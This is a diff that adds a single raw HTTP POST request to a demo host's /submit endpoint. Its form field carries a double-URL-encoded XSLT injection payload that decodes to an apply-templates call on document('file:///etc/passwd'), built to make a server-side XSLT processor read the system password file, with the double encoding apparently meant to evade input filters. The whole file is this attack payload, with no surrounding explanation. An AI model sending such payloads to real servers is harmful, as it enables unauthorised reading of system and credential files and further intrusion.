@@ -1,0 +1,7 @@
+POST /submit HTTP/1.1
+Host: demo.example.com
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 134
+Connection: close
+
+input=%253Cxsl%253Aapply-templates%2Bselect%253D%2522document%2528%2527file%253A%252F%252F%252Fetc%252Fpasswd%2527%2529%2522%252F%253E
